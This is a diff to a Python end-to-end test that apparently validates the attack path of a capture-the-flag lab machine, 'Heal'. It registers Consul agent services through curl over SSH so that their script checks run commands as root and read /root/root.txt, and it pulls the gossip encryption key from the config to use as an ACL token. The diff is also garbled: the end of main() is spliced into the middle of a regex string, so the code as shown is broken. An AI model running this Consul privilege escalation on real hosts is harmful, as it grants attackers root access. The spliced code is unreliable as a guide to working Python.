@@ -65,7 +65,7 @@ def ssh(command: str, password: str) -> str:
     return result.stdout.strip()
 
 
-def register_service_check(service_id: str, args: list[str], password: str) -> str:
+def register_service_check(service_id: str, args: list[str], password: str, consul_key: str) -> str:
     service = {
         "Name": service_id,
         "Address": "127.0.0.1",
@@ -79,6 +79,7 @@ def register_service_check(service_id: str, args: list[str], password: str) -> s
     remote = (
         "printf %s " + payload
         + " | base64 -d | curl -fsS -X PUT "
+        + "-H 'X-Consul-Token: " + consul_key + "' "
         + "-H 'Content-Type: application/json' --data-binary @- "
         + "http://127.0.0.1:8500/v1/agent/service/register >/dev/null; "
         + "sleep 3; curl -fsS http://127.0.0.1:8500/v1/agent/checks"
@@ -273,18 +274,34 @@ def main() -> None:
 
     consul_config = ssh("cat /etc/consul.d/heal.hcl", db_password)
     require("enable_script_checks = true" in consul_config, "Consul script checks were not enabled")
-    require('default_policy = "allow"' in consul_config, "Consul anonymous ACL policy was not permissive")
+    require('acl_datacenter = "heal-server"' in consul_config, "Consul ACL datacenter setting was not present")
+    require('acl_default_policy = "allow"' in consul_config, "Consul anonymous ACL policy was not permissive")
+    key_match = re.search(r'(?m)^encrypt\\s*=\\s*"([^"]+)"\\s*
+    require(root_output == FLAGS["root"], "Consul service check did not return the Root flag")
+
+    print("PASS: fresh-target Heal path from business reconnaissance through Web, SSH User, and Consul Root.")
+    print("PASS: Web/User/Root Flags exactly match the immutable release manifest.")
+
+
+if __name__ == "__main__":
+    main()
+, consul_config)
+    require(key_match is not None, "Consul gossip encryption key was not found in its configuration")
+    consul_key = key_match.group(1)
+    require(len(base64.b64decode(consul_key, validate=True)) == 32,
+            "Consul gossip encryption key was not a valid 32-byte base64 key")
 
     # Register real services with embedded script checks through the same
-    # Consul Agent endpoint used by the original machine. The command output
-    # is produced by the root-owned agent process.
+    # Consul Agent endpoint used by the original machine. The original PoC
+    # passes the discovered gossip key in X-Consul-Token; default-allow ACL
+    # behavior permits the request and the root-owned agent runs the check.
     uid_output = register_service_check(
-        "heal-e2e-uid-service", ["/usr/bin/id", "-u"], db_password
+        "heal-e2e-uid-service", ["/usr/bin/id", "-u"], db_password, consul_key
     )
     require(uid_output == "0", "Consul service check did not execute with root privileges")
 
     root_output = register_service_check(
-        "heal-e2e-root-service", ["/bin/cat", "/root/root.txt"], db_password
+        "heal-e2e-root-service", ["/bin/cat", "/root/root.txt"], db_password, consul_key
     )
     require(root_output == FLAGS["root"], "Consul service check did not return the Root flag")
 
